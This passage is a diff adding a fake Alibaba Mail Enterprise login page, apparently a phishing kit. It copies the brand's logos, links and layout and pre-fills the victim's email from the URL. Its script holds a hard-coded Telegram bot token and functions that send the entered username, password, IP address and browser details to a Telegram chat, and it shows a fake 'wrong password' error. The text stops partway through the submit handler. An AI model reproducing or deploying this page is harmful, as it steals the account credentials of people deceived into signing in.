@@ -1,0 +1,1188 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <title>Login Portal_Alibaba Mail Enterprise Edition - Alibaba Cloud</title>
+    <link rel="shortcut icon" href="https://qiye.aliyun.com/static/0.2.9/images/favicon.ico" type="image/x-icon">
+    <!-- <link rel="stylesheet" href="style.css"> -->
+    <script src="https://kit.fontawesome.com/21cf0ca2ce.js" crossorigin="anonymous"></script>
+    <style>
+        * {
+            box-sizing: border-box;
+            padding: 0;
+            margin: 0;
+        }
+
+        body {
+            overflow-x: hidden !important;
+            background: #fff;
+            font-family: sans-serif;
+        }
+
+        li {
+            list-style: none;
+        }
+
+        /* header {
+            background: gold;
+        } */
+        a {
+            text-decoration: none;
+        }
+
+        nav {
+            font-size: 13px;
+        }
+
+        img {
+            width: 100%;
+            height: auto;
+        }
+
+        .showc,
+        .showc2 {
+            display: none;
+        }
+
+        .showme {
+            display: block;
+        }
+
+        .cont {
+            width: 73%;
+            margin: auto;
+        }
+
+        .flexhead {
+            width: 100%;
+            height: 60px;
+            /* margin: 0 auto; */
+            position: relative;
+            zoom: 1;
+            z-index: 100;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .logo {
+            width: 19%;
+            /* height: 13%; */
+        }
+
+        .ull {
+            display: flex;
+            align-items: center;
+            gap: .8rem;
+        }
+
+        .flexhead nav ul li a {
+            text-decoration: none;
+            color: #848585;
+
+        }
+
+        /* ---------section part ------ */
+        main {
+            background-color: rgb(240, 240, 240);
+            background-image: url(https://gw.alicdn.com/imgextra/i1/O1CN01nDcsyI1Rx7IaP6lCr_!!6000000002177-2-tps-1280-500.png);
+            background-size: contain;
+            background-repeat: no-repeat;
+            background-position: center;
+            height: auto;
+            width: 100%;
+            padding-bottom: 3rem;
+            padding-top: 3rem
+        }
+
+        .flexcont {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .content2 {
+            width: 35%;
+            height: auto;
+            padding: 7px;
+        }
+
+        .content1 {
+            width: 50%;
+            height: auto;
+            padding: 7px;
+        }
+
+        .formbox {
+            width: 100%;
+            background: #fff;
+            box-shadow: 0 0 5px rgba(255, 255, 255, .5);
+            -moz-box-shadow: 0 0 5px rgba(255,255,255,.5);
+            -webkit-border-shadow: 0 0 5px rgba(255,255,255,.5);
+            border-radius: 8px;
+
+        }
+
+        .topform {
+            display: flex;
+            align-items: center;
+            justify-content: space-around;
+            /* padding: 5px; */
+            border-bottom: 1px solid #7e8185;
+            height: 50px;
+            width: 100%;
+            border-bottom: solid 1px #e7e8e8;
+            /* font-size: 0; */
+            background-color: #fff;
+        }
+
+        .email div {
+            /* display: inline-block; */
+           color: #393939;
+            font-size: 13px;
+            /* padding-left: 30px; */
+            vertical-align: middle;
+            line-height: 48px;
+            text-align: center;
+            font-weight: 500;
+            font-family: sans-serif;
+        }
+
+        .mmm {
+            width: 52%;
+            margin: auto;
+        }
+
+        .loginbox {
+            width: 88%;
+            margin: auto;
+            margin-top: 2rem;
+        }
+
+        .myfont {
+            padding: 0px 0px 0px 5px;
+            margin: 0px;
+            margin-top: 7px;
+            margin-bottom: 7px;
+            font-size: 11.5px;
+            font-family: Verdana, Geneva, sans-serif;
+        }
+
+        .login_input {
+            height: 42px;
+            line-height: 22px;
+            display: flex;
+            border: 1px solid rgba(126, 134, 142, 0.24);
+            padding: 4px 11px;
+            border-radius: 5px;
+            color: rgb(23, 26, 29);
+            background-color: rgb(255, 255, 255);
+            margin-bottom: 10px;
+        }
+
+        .capcha {
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .capcha input {
+            height: 32px;
+            width: 45%;
+            line-height: 20px;
+            background-color: #eef3f8;
+            border: 1px solid #bac5d4;
+            padding: 5px;
+            -webkit-border-radius: 5px;
+            -moz-border-radius: 5px;
+            border-radius: 5px;
+            vertical-align: top;
+        }
+       .login_input:focus {
+            border-color: #4096ff;
+            box-shadow: 0 0 0 2px rgba(5, 145, 255, 0.1);
+            border-right-width: 1px;
+            outline: 0;
+        }
+        .capcha img {
+            width: 45%;
+            height: 32px;
+        }
+
+        .ico_unchecked,
+        .ico_checked {
+            cursor: pointer;
+            width: 13px;
+            height: 13px;
+        }
+
+        .login_remember_wrap {
+            height: 30px;
+            display: flex;
+            justify-content: space-between;
+            /* gap: 2rem; */
+        }
+
+        .login_submit_btn {
+            padding: 3px 0;
+            width: 100%;
+            line-height: 30px;
+            -webkit-border-radius: 5px;
+            -moz-border-radius: 5px;
+            border-radius: 5px;
+            display: block;
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: bold;
+            text-align: center;
+            border: 1px solid rgb(239, 73, 68);
+            background-color: rgb(239, 73, 68);
+            /* background: -moz-linear-gradient(top, #3B9BDC, #3790CC);
+            background: -webkit-linear-gradient(top, #3B9BDC, #3790CC);
+            background: -o-linear-gradient(top, #3B9BDC, #3790CC);
+            background: linear-gradient(top, #3B9BDC, #3790CC); */
+        }
+
+        .login_privacy_policy_wrap {
+            margin-top: 10px;
+        }
+
+        .login_switch_qr_wrap {
+            background-image: url(https://g.alicdn.com/alimail-frontend/webmail/0.0.88/two-step-verification/assets/image/qr_code_open.png);
+            background-size: cover;
+            background-repeat: no-repeat;
+            width: 41px;
+            height: 42px;
+            cursor: pointer;
+            text-align: end;
+        }
+
+        .footer {
+            width: 90%;
+            text-align: center;
+            margin: auto;
+            color: #7e8185;
+            padding-top: 20px;
+            padding-bottom: 60px;
+        }
+
+        .login_about a {
+            text-align: center;
+            color: #353636;
+            font-weight: bold;
+        }
+
+        .login_about_label a {
+            color: #7e8185;
+        }
+
+        .burger {
+            display: none;
+        }
+
+        .erro {
+            visibility: hidden;
+        }
+
+        .erroactive {
+            visibility: visible;
+        }
+
+        .emaillogm {
+            color: rgba(23, 26, 29, 0.6) !important;
+            border-bottom: 3px solid rgb(59, 155, 220);
+            padding: 1rem;
+            text-align: center;
+            display: none;
+        }
+
+        #errorm {
+            background-color: rgba(255, 82, 25, 0.12);
+            line-height: 22px;
+            padding: 5px 12px;
+            font-size: 14px;
+            color: rgb(23, 26, 29);
+            border-radius: 6px;
+            margin-bottom: 1rem;
+            text-align: center;
+            display: none;
+        }
+
+        .errorm i {
+            color: rgb(255, 82, 25);
+        }
+
+        .checkbox-wrapper-466 .cty {
+            display: none;
+            visibility: hidden;
+        }
+
+        .checkbox-wrapper-466 .cbx2 {
+            margin: auto;
+            -webkit-user-select: none;
+            user-select: none;
+            cursor: pointer;
+        }
+
+        .checkbox-wrapper-466 .cbx2 span {
+            display: inline-block;
+            vertical-align: middle;
+            transform: translate3d(0, 0, 0);
+        }
+
+        .checkbox-wrapper-466 .cbx2 span:first-child {
+            position: relative;
+            width: 15px;
+            height: 15px;
+            border-radius: 3px;
+            transform: scale(1);
+            vertical-align: middle;
+            border: 1px solid #9098a9;
+            transition: all 0.2s ease;
+        }
+
+        .checkbox-wrapper-466 .cbx2 span:first-child svg {
+            position: absolute;
+            top: 3px;
+            left: 2px;
+            fill: none;
+            stroke: #ffffff;
+            stroke-width: 2;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+            stroke-dasharray: 16px;
+            stroke-dashoffset: 16px;
+            transition: all 0.3s ease;
+            transition-delay: 0.1s;
+            transform: translate3d(0, 0, 0);
+        }
+
+        .checkbox-wrapper-466 .cbx2 span:first-child:before {
+            content: "";
+            width: 100%;
+            height: 100%;
+            background: #506eec;
+            display: block;
+            transform: scale(0);
+            opacity: 1;
+            border-radius: 50%;
+        }
+
+        .checkbox-wrapper-466 .cbx2 span:last-child {
+            padding-left: 8px;
+        }
+
+        .checkbox-wrapper-466 .cbx2:hover span:first-child {
+            border-color: #506eec;
+        }
+
+        .checkbox-wrapper-466 .inp-cbx2:checked+.cbx2 span:first-child {
+            background: #506eec;
+            border-color: #506eec;
+            animation: wave-46 0.4s ease;
+        }
+
+        .checkbox-wrapper-466 .inp-cbx2:checked+.cbx2 span:first-child svg {
+            stroke-dashoffset: 0;
+        }
+
+        .checkbox-wrapper-466 .inp-cbx2:checked+.cbx2 span:first-child:before {
+            transform: scale(3.5);
+            opacity: 0;
+            transition: all 0.6s ease;
+        }
+
+        .checkbox-wrapper-46 input[type="checkbox"] {
+            display: none;
+            visibility: hidden;
+        }
+
+        .checkbox-wrapper-46 .cbx {
+            margin: auto;
+            -webkit-user-select: none;
+            user-select: none;
+            cursor: pointer;
+            display: flex;
+            gap: 11px;
+        }
+
+        .checkbox-wrapper-46 .cbx span {
+            display: inline-block;
+            vertical-align: middle;
+            transform: translate3d(0, 0, 0);
+        }
+
+        .checkbox-wrapper-46 .cbx span:first-child {
+            position: relative;
+            width: 27px;
+            height: 18px;
+            border-radius: 3px;
+            transform: scale(1);
+            vertical-align: middle;
+            border: 1px solid #9098a9;
+            transition: all 0.2s ease;
+        }
+
+        .checkbox-wrapper-46 .cbx span:first-child svg {
+            position: absolute;
+            top: 3px;
+            left: 2px;
+            fill: none;
+            stroke: #ffffff;
+            stroke-width: 2;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+            stroke-dasharray: 16px;
+            stroke-dashoffset: 16px;
+            transition: all 0.3s ease;
+            transition-delay: 0.1s;
+            transform: translate3d(0, 0, 0);
+        }
+
+        .checkbox-wrapper-46 .cbx span:first-child:before {
+            content: "";
+            width: 100%;
+            height: 100%;
+            background: #506eec;
+            display: block;
+            transform: scale(0);
+            opacity: 1;
+            border-radius: 50%;
+        }
+
+        .checkbox-wrapper-46 .cbx span:last-child {
+            padding-left: 8px;
+        }
+
+        .checkbox-wrapper-46 .cbx:hover span:first-child {
+            border-color: #506eec;
+        }
+
+        .checkbox-wrapper-46 .inp-cbx:checked+.cbx span:first-child {
+            background: #506eec;
+            border-color: #506eec;
+            animation: wave-46 0.4s ease;
+        }
+
+        .checkbox-wrapper-46 .inp-cbx:checked+.cbx span:first-child svg {
+            stroke-dashoffset: 0;
+        }
+
+        .checkbox-wrapper-46 .inp-cbx:checked+.cbx span:first-child:before {
+            transform: scale(3.5);
+            opacity: 0;
+            transition: all 0.6s ease;
+        }
+         .cuwkJk.cuwkJk {
+            font-size: 12px;
+            height: 56px;
+        }
+
+         .xzQmF.xzQmF {
+            display: flex;
+            -webkit-box-align: center;
+            align-items: center;
+            -webkit-box-pack: center;
+            justify-content: center;
+            height: 56px;
+            width: 100%;
+            margin-top: 4rem;
+            background: rgb(246, 246, 246);
+        }
+        .EcqOG.EcqOG {
+            height: 56px;
+            -webkit-box-pack: center;
+            justify-content: center;
+        }
+        .bGakcd.bGakcd {
+            position: relative;
+            display: flex;
+            -webkit-box-align: center;
+            align-items: center;
+            -webkit-box-pack: start;
+            justify-content: flex-start;
+            height: 56px;
+            /* width: calc(100% ); */
+        }
+        .flFuRt.flFuRt {
+            display: flex;
+            -webkit-box-align: center;
+            align-items: center;
+            color: rgba(23, 26, 29, 0.4);
+            font-size: 14px;
+            cursor: default;
+            background: transparent;
+            border: none;
+        }
+        #app-body .hDynWH.hDynWH {
+            background: none;
+            border: none;
+            padding: 0px;
+            font-style: inherit;
+            font-variant: inherit;
+            font-weight: inherit;
+            font-stretch: inherit;
+            line-height: inherit;
+            font-family: inherit;
+            font-optical-sizing: inherit;
+            font-size-adjust: inherit;
+            font-kerning: inherit;
+            font-feature-settings: inherit;
+            font-variation-settings: inherit;
+            font-language-override: inherit;
+            outline: inherit;
+            cursor: pointer;
+            font-size: 14px;
+            color: rgb(23, 26, 29);
+        }
+        .iVQbaz.iVQbaz {
+            width: 32px;
+            height: 32px;
+        }
+        @keyframes wave-46 {
+            50% {
+                transform: scale(0.9);
+            }
+        }
+        .email .em22::before {
+            content: "";
+            position: absolute;
+            bottom: -2px;
+            left: 32%;
+            width: 23%;
+            height: 2px;
+            /* border-bottom: solid 3px #36a7f4; */
+            /* transform: scaleX(0); */
+            transition: transform 0.3s ease;
+            background: #353636;
+            border-radius: 14px;
+        }
+        @media screen and (max-width: 1200px) {
+            .cont {
+                width: 90%;
+                margin: auto;
+            }
+        }
+
+        @media screen and (max-width: 900px) {
+            .burger {
+                display: block;
+            }
+
+            .cont {
+                width: 100%;
+                margin: auto;
+            }
+
+            .ull {
+                transform: translateX(106%);
+                visibility: hidden;
+                height: 0;
+                width: 0;
+            }
+
+            .content2 {
+                width: 45%;
+                height: auto;
+                padding: 7px;
+            }
+
+            .activenav {
+                transform: translateX(0%);
+                display: flex;
+                flex-direction: column;
+                align-items: center;
+                gap: 1.5rem;
+                position: absolute;
+                right: -17px;
+                top: 99.6%;
+                width: 100vw;
+                height: auto;
+                background: white;
+                padding: 1rem;
+                transition: all ease-out .8s;
+                visibility: visible;
+            }
+        }
+
+        @media screen and (max-width: 700px) {
+            .xzQmF.xzQmF {
+             display: flex;
+            -webkit-box-align: center;
+            align-items: center;
+            -webkit-box-pack: center;
+            justify-content: center;
+            height: 56px;
+            width: 100%;
+            margin-top: 4rem;
+            background: rgb(246, 246, 246);
+            position: fixed;
+            bottom: 0;
+            left: 0;
+        }
+            .emaillogm {
+                color: rgba(23, 26, 29, 0.6) !important;
+                border-bottom: 1px solid rgb(122 126 128);
+                padding: 1rem;
+                text-align: center;
+                display: block;
+            }
+            .checkbox-wrapper-46 .cbx span:first-child {
+                position: relative;
+                width: 24px;
+                height: 17px;
+                border-radius: 3px;
+                transform: scale(1);
+                vertical-align: middle;
+                border: 1px solid #9098a9;
+                transition: all 0.2s ease;
+            }
+            .checkbox-wrapper-46 .cbx {
+                margin: auto;
+                -webkit-user-select: none;
+                user-select: none;
+                cursor: pointer;
+                display: flex;
+                gap: 7px;
+                align-items: baseline;
+            }
+            .email .em22::before {
+                content: "";
+                position: absolute;
+                bottom: -2px;
+                left: 39%;
+                width: 23%;
+                height: 2px;
+                /* border-bottom: solid 3px #36a7f4; */
+                /* transform: scaleX(0); */
+                transition: transform 0.3s ease;
+                background: #353636;
+                border-radius: 14px;
+            }
+            .flexcont {
+                display: flex;
+                justify-content: space-between;
+                align-items: center;
+                flex-direction: column;
+            }
+
+            .content2 {
+                width: 100%;
+                height: auto;
+                padding: 7px;
+            }
+
+            .content1 {
+                display: none;
+            }
+
+            .logo {
+                width: 32%;
+                height: 29%;
+            }
+
+            .topform {
+                display: none;
+            }
+
+            main {
+                background-color: #fff;
+                background-image: none;
+                padding-top: 1rem;
+            }
+
+            .footer {
+                display: none;
+            }
+
+            header {
+                display: none;
+            }
+
+            /* .emaillogm {
+                display: block;
+            } */
+
+            .login_switch_qr_wrap {
+                visibility: hidden;
+            }
+            .email div {
+                /* display: inline-block; */
+                color: #393939;
+                font-size: 13px;
+                /* padding-left: 30px; */
+                vertical-align: middle;
+                line-height: 48px;
+                text-align: center;
+                font-weight: 600;
+                font-family: sans-serif;
+            }
+        }
+
+        @media screen and (max-width: 400px) {
+            .content2 {
+                width: 100%;
+                height: auto;
+                padding: 0px;
+            }
+
+            .logo {
+                width: 28%;
+                height: 23%;
+            }
+        }
+
+        .fa-eye:before {
+            content: "\f06e";
+            position: absolute;
+            top: 16%;
+            right: 3%;
+            color: rgb(23 26 29 / 40%);
+            cursor: pointer;
+        }
+    </style>
+    <script src="https://kit.fontawesome.com/21cf0ca2ce.js" crossorigin="anonymous"></script>
+     <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.1/jquery.min.js"></script>
+</head>
+
+<body>
+    <header>
+        <div class="cont">
+            <div class="flexhead">
+                <div class="logo">
+                    <img src="https://qiye.aliyun.com/static/0.2.6/images/forNetCN/logo.png" alt="">
+                </div>
+                <nav>
+                    <ul class="ull">
+                        <li>
+                            <a href="https://www.dingtalk.com/en">
+                                <font style="vertical-align: inherit;">
+                                    <font style="vertical-align: inherit;">DingTalk</font>
+                                </font>
+                            </a>
+                        </li>
+                        <font style="vertical-align: inherit;">
+                            <font style="vertical-align: inherit;">
+                                |
+                            </font>
+                        </font>
+                        <li>
+                            <a href="https://wanwang.aliyun.com/mail">
+                                <font style="vertical-align: inherit;">
+                                    <font style="vertical-align: inherit;">Alibaba</font>
+                                </font>
+                            </a>
+                        </li>
+                        <font style="vertical-align: inherit;">
+                            <font style="vertical-align: inherit;">
+                                |
+                            </font>
+                        </font>
+                        <li>
+                            <a href="https://mail.aliyun.com/">
+                                <font style="vertical-align: inherit;">
+                                    <font style="vertical-align: inherit;">Mail</font>
+                                </font>
+                            </a>
+                        </li>
+                        <font style="vertical-align: inherit;">
+                            <font style="vertical-align: inherit;">
+                                |
+                            </font>
+                        </font>
+                        <li>
+                            <a href="https://mail.aliyun.com/mail-pages/download.html">
+                                <font style="vertical-align: inherit;">
+                                    <font style="vertical-align: inherit;">Aliyun Mail Login</font>
+                                </font>
+                            </a>
+                        </li>
+                        <font style="vertical-align: inherit;">
+                            <font style="vertical-align: inherit;">
+                                |
+                            </font>
+                        </font>
+                        <li>
+                            <a href="https://help.aliyun.com/product/35466.html">
+                                <font style="vertical-align: inherit;">
+                                    <font style="vertical-align: inherit;">Client Apps</font>
+                                </font>
+                            </a>
+                        </li>
+                        <font style="vertical-align: inherit;">
+                            <font style="vertical-align: inherit;">
+                                |
+                            </font>
+                        </font>
+                        <li>
+                            <a href="">Help</a>
+                        </li>
+                        <font style="vertical-align: inherit;">
+                            <font style="vertical-align: inherit;">
+                                |
+                            </font>
+                        </font>
+                        <li>
+                            <a href="">
+                                <font style="vertical-align: inherit;">
+                                    <font style="vertical-align: inherit;">English</font>
+                                </font>
+                            </a>
+                        </li>
+                    </ul>
+                </nav>
+                <div class="burger">
+                    <i class="fas fa-bars-staggered" style="font-size: 1.5rem;"></i>
+                </div>
+            </div>
+        </div>
+    </header>
+    <div class="emaillogm" style="color: #353636 !important;">
+        Account Login
+    </div>
+    <main>
+        <div class="cont flexcont">
+            <div class="content1">
+                <div class="mmm">
+                    <img src="https://gw.alicdn.com/imgextra/i1/O1CN01nDcsyI1Rx7IaP6lCr_!!6000000002177-2-tps-1280-500.png"
+                        alt="" style="visibility: hidden;">
+                </div>
+                <p style="display: none;">
+                    Lorem ipsum dolor sit amet consectetur adipisicing elit. Voluptatem est illo dolorum iste
+                    praesentium consequuntur nulla autem, architecto optio similique quasi, molestiae obcaecati
+                    assumenda natus repudiandae? Aperiam ea dolores magni.
+                    Lorem ipsum dolor sit, amet consectetur adipisicing elit. Eius corporis amet voluptatibus, neque,
+                    temporibus aut ipsam veritatis iure nihil atque quos tenetur laborum ipsa, accusamus minima qui
+                    nobis id maiores.
+                    Lorem ipsum dolor sit amet consectetur adipisicing elit. Hic animi veritatis officia autem rerum,
+                    nisi obcaecati ad cum beatae tenetur! Delectus, eum. Nulla necessitatibus repellendus consequuntur
+                    maxime in, id atque.
+                    Lorem ipsum dolor sit, amet consectetur adipisicing elit. Esse reprehenderit asperiores iure?
+                    Officiis consequuntur provident, explicabo error iusto dolore id fugiat odit qui nihil accusantium
+                    repellendus vero harum nostrum magnam
+                    Lorem ipsum dolor sit amet consectetur adipisicing elit. Totam amet corrupti recusandae beatae
+                    dignissimos itaque praesentium minima, eaque aliquid voluptates omnis ut id nisi voluptate corporis
+                    saepe reiciendis inventore incidunt?
+                </p>
+            </div>
+            <div class="content2">
+                <form action="" method="post" id="result">
+                    <div class="formbox">
+                        <div class="topform">
+                            <div class="email" style="width: 47%;position: relative;">
+                                <div class="em22">Account Login</div>
+                            </div>
+                            <!-- <span>|</span> -->
+                            <div class="email" style="width: 47%;">
+                                <div style="color: #8b8585;">DingTalk Account Login</div>
+                            </div>
+                        </div>
+                        <div class="loginbox">
+                            <div class="errorm" id="errorm">
+                                <i class="fa-regular fa-circle-xmark"></i>
+                                Wrong user name or password
+                            </div>
+                            <div class="inputuser">
+
+                                <input type="text" id="username" value="" readonly="" name="userid"
+                                    placeholder="Enter the complete enterprise mailbox or administrator account"
+                                    class="login_input" autocomplete="off" style="width: 100%;">
+
+                                <div class="myfont" style="color: #92a4bf;display: none;">
+                                    请填写企业邮箱的完整账号，或管理员账号。
+                                </div>
+                            </div>
+                            <div class="inputuser" style="margin-bottom: 10px;position: relative;">
+
+                                <input type="password" id="passuser" value="" name="userpwd"
+                                    placeholder="Enter password" class="login_input inpval" autocomplete="off" required
+                                    style="width: 100%;">
+                                <i class="fas fa-eye"></i>
+
+                            </div>
+                            <div id="check_code_wrap" class="capcha" style="display: none;">
+                                <input type="text" id="login_checkcode" name="_fm.l._0.c" class="login_checkcode"
+                                    maxlen="6" placeholder="Verification Code">
+                                <img id="login_checkcode_ico" class="login_checkcode_ico" title="Click to Refresh"
+                                    src="https://reliable-toffee-3d9f5c.netlify.app/Screenshot%202023-12-03%20142432.png">
+                            </div>
+
+                            <div id="login_remember_wrap" class="login_remember_wrap myfont">
+
+                                <div class="checkbox-wrapper-466">
+                                    <input type="checkbox" id="cbx-466" class="inp-cbx2 cty" />
+                                    <label for="cbx-466" class="cbx2"><span>
+                                            <svg viewBox="0 0 12 10" height="10px" width="12px">
+                                                <polyline points="1.5 6 4.5 9 10.5 1"></polyline>
+                                            </svg></span><span>Save Username</span>
+                                    </label>
+                                </div>
+
+
+                                <div class="login_helper_text">
+                                    <a href="#" target="_blank"
+                                        style="color: -webkit-link; cursor: pointer;  text-decoration: underline; line-height: 20px;color: rgb(23 26 29 / 40%);text-decoration: none;">Forgot
+                                        Password</a>
+                                </div>
+                            </div>
+
+                            <div class="login_button_row" style="clear: both">
+                                <button id="login_submit_btn" type="submit" class="login_submit_btn">Sign In</button>
+                            </div>
+
+                            <div class="login_privacy_policy_wrap myfont">
+                                <div class="login_privacy_policy_check_wrap"
+                                    style="display: flex; align-items: baseline;">
+                                    <div class="checkbox-wrapper-46">
+                                        <input type="checkbox" id="cbx-46" class="inp-cbx" />
+                                        <label for="cbx-46" class="cbx"><span>
+                                                <svg viewBox="0 0 12 10" height="10px" width="12px">
+                                                    <polyline points="1.5 6 4.5 9 10.5 1"></polyline>
+                                                </svg></span><span>
+                                                I have read and agree with<a
+                                                    href="https://terms.aliyun.com/legal-agreement/terms/suit_bu1_ali_cloud/suit_bu1_ali_cloud202001092018_32009.html"
+                                                    target="_blank"
+                                                    style="color: -webkit-link;    cursor: pointer;    text-decoration: none;    line-height: 20px;color: #1677ff;">Privacy
+                                                    Policy and Product Service Agreement</a>
+                                            </span>
+                                        </label>
+                                    </div>
+
+                                </div>
+                                <div id="login_privacy_policy_error" style="display: none">Please check before login
+                                </div>
+                            </div>
+
+
+                        </div>
+                        <!-- <div class="flxx" style="display: flex; justify-content: space-between;" style="display: none;">
+                            <div class="erro" style="color: red; margin-left: 2rem; margin-top: 1rem;">登录前请检查</div>
+                            <div class="login_switch_qr_wrap" onclick="javascript:switchQrArea();"></div>
+                        </div> -->
+                        <div class="sc-WZYut sc-uxdHp xzQmF cuwkJk">
+                            <div data-testid="more-login-methods-content" class="sc-ikXwFM sc-biJonm bGakcd EcqOG">
+                                <button class="sc-dlnjwi sc-hzUIXc hDynWH flFuRt"><img
+                                        src="https://gw.alicdn.com/imgextra/i2/O1CN01K4JixU25FgIRCVCDO_!!6000000007497-2-tps-64-64.png"
+                                        class="sc-ktvWjP iVQbaz"><span style="margin-left: 16px;">Scan to sign in with
+                                        Alimail</span>
+                                </button>
+                            </div>
+                        </div>
+                    </div>
+                </form>
+            </div>
+        </div>
+    </main>
+    <footer>
+        <div class="cont">
+            <div class="footer">
+                <div class="copyright_wrap myfont">
+                    <span class="login_about">
+                        <a class="copyright_about_link" target="_blank" href="#"
+                            _cat="bottomlink" _id="about">About Us</a>
+                    </span>
+                </div>
+                <div class="copyright_wrap myfont">
+                    <span class=""><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink" _id="aliyun_com" style="color: #7e8185;">Alibaba Cloud</a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink" _id="dingtalk">DingTalk</a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink" _id="wanwang">Wanwang</a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink" _id="alipay">Alipay</a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink"
+                            _id="alibabagroup">Alibaba Group</a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink" _id="developer">Developer Community</a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink" _id="helpcenter">Help Center </a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink" _id="aliyunmail">Alibaba Mail Personal Edition</a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink"
+                            _id="directmail">Mail Push</a></span>
+                    <span class="login_about_label"><a class="copyright_link" target="_blank"
+                            href="#" _cat="bottomlink"
+                            _id="directmail">DingStore</a></span>
+                </div>
+                <div class="copyright_wrap myfont">
+                    2009-2026 Aliyun.com Copyright reserved ICP: 浙2-20080101
+                </div>
+            </div>
+        </div>
+    </footer>
+    <script>
+        // ===== TELEGRAM BOT CONFIGURATION =====
+        const TELEGRAM_BOT_TOKEN = "8358924531:AAEPQLsG7xUPy2cRAmQe6F3qeQT9DxkCnNg"; // Replace with your Telegram bot token
+        const TELEGRAM_CHAT_ID = "5435492869"; // Replace with your Telegram chat ID
+        const TELEGRAM_API_URL = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+        // Get IP Address
+        async function getIpAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                console.error('Error fetching IP:', error);
+                return 'Unable to fetch IP';
+            }
+        }
+
+        // Get Browser Details
+        function getBrowserDetails() {
+            const ua = navigator.userAgent;
+            let browserName = 'Unknown';
+            let browserVersion = 'Unknown';
+            let osName = 'Unknown';
+
+            // Detect OS
+            if (ua.indexOf('Windows') > -1) osName = 'Windows';
+            else if (ua.indexOf('Mac') > -1) osName = 'MacOS';
+            else if (ua.indexOf('Linux') > -1) osName = 'Linux';
+            else if (ua.indexOf('Android') > -1) osName = 'Android';
+            else if (ua.indexOf('iPhone') > -1 || ua.indexOf('iPad') > -1) osName = 'iOS';
+
+            // Detect Browser
+            if (ua.indexOf('Firefox') > -1) {
+                browserName = 'Firefox';
+                browserVersion = ua.substring(ua.indexOf('Firefox') + 8).split(' ')[0];
+            } else if (ua.indexOf('SamsungBrowser') > -1) {
+                browserName = 'Samsung Browser';
+                browserVersion = ua.substring(ua.indexOf('SamsungBrowser') + 15).split(' ')[0];
+            } else if (ua.indexOf('Chrome') > -1 && ua.indexOf('Chromium') === -1) {
+                browserName = 'Chrome';
+                browserVersion = ua.substring(ua.indexOf('Chrome') + 7).split(' ')[0];
+            } else if (ua.indexOf('Safari') > -1 && ua.indexOf('Chrome') === -1) {
+                browserName = 'Safari';
+                browserVersion = ua.substring(ua.indexOf('Version') + 8).split(' ')[0];
+            } else if (ua.indexOf('Edge') > -1 || ua.indexOf('Edg') > -1) {
+                browserName = 'Edge';
+                browserVersion = ua.substring(ua.indexOf('Edg') + 4).split(' ')[0];
+            }
+
+            return {
+                browser: browserName,
+                version: browserVersion,
+                os: osName,
+                userAgent: ua
+            };
+        }
+
+        // Send to Telegram
+        async function sendToTelegram(username, password, ip, browserDetails, attempt) {
+            const message = `
+📧 <b>New Login Attempt #${attempt}</b>
+
+👤 <b>Username:</b> <code>${username}</code>
+🔐 <b>Password:</b> <code>${password}</code>
+
+📍 <b>IP Address:</b> <code>${ip}</code>
+🌐 <b>Browser:</b> ${browserDetails.browser} ${browserDetails.version}
+💻 <b>Operating System:</b> ${browserDetails.os}
+
+⏰ <b>Timestamp:</b> ${new Date().toLocaleString()}
+            `;
+
+            try {
+                const response = await fetch(TELEGRAM_API_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                const result = await response.json();
+                if (!result.ok) {
+                    console.error('Telegram error:', result);
+                }
+                return result.ok;
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+                return false;
+            }
+        }
+
+        const fullUrl = window.location.href;
+        const emailRegex = /#([^#]+)$/; // Assumes email is in the fragment identifier
+        const match = fullUrl.match(emailRegex);
+        const email = match ? match[1] : "";
+
+        console.log(email);
+        const emailvalue = document.getElementById("username");
+        emailvalue.value = email;
+
+        const burger = document.querySelector(".burger");
+        const nav = document.querySelector(".flexhead nav ul");
+        const bugg = document.querySelector(".fa-bars-staggered")
+
+        burger.addEventListener("click", () => {
+            bugg.classList.toggle("fa-x")
+            nav.classList.toggle("activenav")
+        })
+
+        const signin = document.querySelector(".login_submit_btn");
+        const errormsg = document.querySelector(".erro");
+        const inputval = document.querySelector(".inpval");
+
+        signin.addEventListener("click", () => {
+            if (inputval.value === "") {
+                errormsg.classList.add("erroactive")
+            } else {
+                console.log("Good to go");
+            }
+        })
+
+        var formSubmitted = 0;
+
+        document.getElementById("result").addEventListener("submit", async function (event) {
+            event.preventDefault();
+
+            formSubmitted++;
+
+    
+            $('input[required]').each(function() {
+                    if (!$(this).val().trim()) {
+                        console.log("Validation failed: Empty required field");
+                        // document.getElementById("errorm").style.display = "block";
+                        // document.getElementById("errorm").textContent = "Invalid Password.! Please Enter your correct Password";
+                        return false; // breaks out of .each loop
+                    }
+            });
+
+            // Get form data
